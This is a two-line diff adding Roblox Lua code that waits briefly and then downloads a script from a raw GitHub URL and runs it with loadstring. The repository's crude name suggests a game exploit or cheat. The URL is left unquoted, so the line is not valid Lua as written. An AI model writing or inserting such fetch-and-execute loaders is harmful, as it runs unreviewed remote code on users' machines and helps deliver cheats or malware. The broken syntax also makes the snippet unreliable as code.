@@ -1,0 +1,2 @@
+wait("0.2")
+loadstring(game:HttpGet(https://raw.githubusercontent.com/Lissumisback/gunnr-fucka/refs/heads/main/gunner%20fucka%20(open%20source%3F)))()
